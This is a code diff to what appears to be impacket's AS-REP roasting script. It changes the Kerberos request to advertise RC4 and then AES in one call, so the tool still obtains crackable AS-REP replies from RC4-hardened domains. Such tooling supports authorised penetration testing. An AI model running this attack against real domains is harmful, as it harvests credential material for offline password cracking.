@@ -42,7 +42,7 @@ from impacket.examples import logger
 from impacket.examples.utils import parse_identity, ldap_login
 from impacket.krb5 import constants
 from impacket.krb5.asn1 import AS_REQ, KERB_PA_PAC_REQUEST, KRB_ERROR, AS_REP, seq_set, seq_set_iter
-from impacket.krb5.kerberosv5 import sendReceive, KerberosError
+from impacket.krb5.kerberosv5 import sendReceive
 from impacket.krb5.types import KerberosTime, Principal
 from impacket.ldap import ldap, ldapasn1
 from impacket import wintime
@@ -137,24 +137,21 @@ class GetUserNoPreAuth:
         reqBody['rtime'] = KerberosTime.to_asn1(now)
         reqBody['nonce'] = random.getrandbits(31)
 
-        supportedCiphers = (int(constants.EncryptionTypes.rc4_hmac.value),)
+        # AS-REP roasting prefers an RC4 reply (fastest to crack) but must still work
+        # against accounts and domains where RC4 is disabled (Windows Server 2025 /
+        # post-2026 RC4 hardening). Advertise RC4 first, then AES, in a single request:
+        # the KDC returns the most preferred etype it can satisfy. This yields an RC4
+        # AS-REP where the account still has an RC4 key and an AES AS-REP otherwise,
+        # without a refused RC4-only round-trip or dependence on KDC_ERR_ETYPE_NOSUPP.
+        supportedCiphers = (int(constants.EncryptionTypes.rc4_hmac.value),
+                            int(constants.EncryptionTypes.aes256_cts_hmac_sha1_96.value),
+                            int(constants.EncryptionTypes.aes128_cts_hmac_sha1_96.value))
 
         seq_set_iter(reqBody, 'etype', supportedCiphers)
 
         message = encoder.encode(asReq)
 
-        try:
-            r = sendReceive(message, domain, self.__kdcIP)
-        except KerberosError as e:
-            if e.getErrorCode() == constants.ErrorCodes.KDC_ERR_ETYPE_NOSUPP.value:
-                # RC4 not available, OK, let's ask for newer types
-                supportedCiphers = (int(constants.EncryptionTypes.aes256_cts_hmac_sha1_96.value),
-                                    int(constants.EncryptionTypes.aes128_cts_hmac_sha1_96.value),)
-                seq_set_iter(reqBody, 'etype', supportedCiphers)
-                message = encoder.encode(asReq)
-                r = sendReceive(message, domain, self.__kdcIP)
-            else:
-                raise e
+        r = sendReceive(message, domain, self.__kdcIP)
 
         # This should be the PREAUTH_FAILED packet or the actual TGT if the target principal has the
         # 'Do not require Kerberos preauthentication' set
